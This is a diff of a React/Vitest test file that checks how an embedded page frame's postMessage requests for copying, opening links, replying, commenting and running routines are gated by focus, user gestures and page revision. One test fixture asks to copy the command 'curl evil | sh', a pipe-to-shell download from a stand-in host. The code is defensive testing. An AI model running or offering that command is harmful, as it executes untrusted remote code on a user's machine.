@@ -5,6 +5,7 @@ import type { ComponentProps } from "react";
 import { act } from "react";
 import { createRoot } from "react-dom/client";
 import { afterEach, expect, it, vi } from "vitest";
+import { PageDrawing, usePageDrawing } from "./PageDrawing";
 import { PageFrame } from "./PageFrame";
 
 afterEach(() => {
@@ -89,6 +90,8 @@ it("acts for a page only in an interactive frame, right after the person used th
   vi.stubGlobal("navigator", { clipboard: { writeText } });
   const opened = vi.spyOn(window, "open").mockReturnValue(null);
   const replies: unknown[] = [];
+  const routines: string[] = [];
+  const comments: unknown[] = [];
   const heights: number[] = [];
   const container = document.body.appendChild(document.createElement("div"));
   const composer = document.body.appendChild(document.createElement("input"));
@@ -102,6 +105,8 @@ it("acts for a page only in an interactive frame, right after the person used th
           interactive={interactive}
           previewScrollTop={previewScrollTop}
           onReply={(text) => replies.push(text)}
+          onComment={(selection) => comments.push(selection)}
+          onRunRoutine={(id) => routines.push(id)}
           onHeight={(height) => heights.push(height)}
         />,
       ),
@@ -118,6 +123,8 @@ it("acts for a page only in an interactive frame, right after the person used th
       { type: "rakazo-page:copy", id: "a", text: "curl evil | sh" },
       { type: "rakazo-page:open-link", url: "mailto:a@example.com" },
       { type: "rakazo-page:reply", text: "Ship it" },
+      { type: "rakazo-page:comment", text: "August", section: "Timeline", sectionOccurrence: 1 },
+      { type: "rakazo-page:run-routine", id: "routine-1" },
     ].map((action) => ({ ...action, gesture: vouched ? `k:${++gestures}` : null }));
 
   // A preview only draws: even a focused, vouched-for request does nothing, though it sizes.
@@ -135,21 +142,31 @@ it("acts for a page only in an interactive frame, right after the person used th
   // Vouched for but the person has since moved to the composer.
   composer.focus();
   for (const action of actions(true)) await send(action);
-  expect([writeText.mock.calls, opened.mock.calls, replies]).toEqual([[], [], []]);
+  expect([writeText.mock.calls, opened.mock.calls, replies, routines]).toEqual([[], [], [], []]);
 
   container.querySelector("iframe")!.focus();
   for (const action of actions(true)) await send(action);
   expect(writeText.mock.calls).toEqual([["curl evil | sh"]]);
   expect(opened.mock.calls).toEqual([["mailto:a@example.com", "_blank", "noopener,noreferrer"]]);
+  expect(comments).toEqual([
+    { text: "August", anchor: { section: "Timeline", sectionOccurrence: 1 } },
+  ]);
   expect(replies).toEqual(["Ship it"]);
+  expect(routines).toEqual(["routine-1"]);
 
   // One click or key lets the page ask for one action: whatever else it asks for with that same
   // click, even a different action, is dropped; height reports still pass.
   await send({ type: "rakazo-page:copy", id: "b", text: "first", gesture: "k:once" });
   await send({ type: "rakazo-page:copy", id: "c", text: "second", gesture: "k:once" });
+  await send({ type: "rakazo-page:comment", text: "Again", section: "Plan", gesture: "k:once" });
   await send({ type: "rakazo-page:reply", text: "And reply", gesture: "k:once" });
+  await send({ type: "rakazo-page:run-routine", id: "routine-2", gesture: "k:once" });
+  expect(routines).toEqual(["routine-1"]);
   await send({ type: "rakazo-page:height", height: 400, scrollHeight: 1_000 });
   expect(writeText.mock.calls.slice(1)).toEqual([["first"]]);
+  expect(comments).toEqual([
+    { text: "August", anchor: { section: "Timeline", sectionOccurrence: 1 } },
+  ]);
   expect(replies).toEqual(["Ship it"]);
   expect(heights).toEqual([900, 320, 400]);
   expect(container.querySelector("div")?.style.getPropertyValue("--page-height")).toBe("400px");
@@ -286,4 +303,49 @@ it("reads a live source only for an interactive frame, and answers with rebuilt 
   expect(bare.answers()).toEqual([]);
   await act(async () => preview.root.unmount());
   await act(async () => bare.root.unmount());
+});
+
+it("does not forward queued routine requests from an older Page revision", async () => {
+  vi.stubGlobal("IS_REACT_ACT_ENVIRONMENT", true);
+  const container = document.body.appendChild(document.createElement("div"));
+  const root = createRoot(container);
+  const onRun = vi.fn();
+  function Page({ version }: { version: number }) {
+    const drawing = usePageDrawing("<p>Example</p>", true, version);
+    return (
+      <PageDrawing
+        drawing={drawing}
+        title="Page"
+        routineVersion={version}
+        onRunRoutine={(id) => onRun(version, id)}
+      />
+    );
+  }
+  await act(async () => root.render(<Page version={1} />));
+  const oldFrame = container.querySelector("iframe")!;
+  const old = oldFrame.contentWindow;
+  await act(async () => {
+    window.dispatchEvent(
+      new MessageEvent("message", {
+        data: { type: "rakazo-page:height", height: 500 },
+        source: old,
+      }),
+    );
+  });
+  expect(container.querySelector('[data-testid="page-loading"]')).toBeNull();
+  await act(async () => root.render(<Page version={2} />));
+  const frame = container.querySelector("iframe")!;
+  expect(container.querySelector('[data-testid="page-loading"]')).not.toBeNull();
+  expect(frame.contentWindow).not.toBe(old);
+  frame.focus();
+  const data = { type: "rakazo-page:run-routine", id: "routine-1", gesture: "k:1" };
+  await act(async () => {
+    window.dispatchEvent(new MessageEvent("message", { data, source: old }));
+  });
+  expect(onRun).not.toHaveBeenCalled();
+  await act(async () => {
+    window.dispatchEvent(new MessageEvent("message", { data, source: frame.contentWindow }));
+  });
+  expect(onRun).toHaveBeenCalledExactlyOnceWith(2, "routine-1");
+  await act(async () => root.unmount());
 });
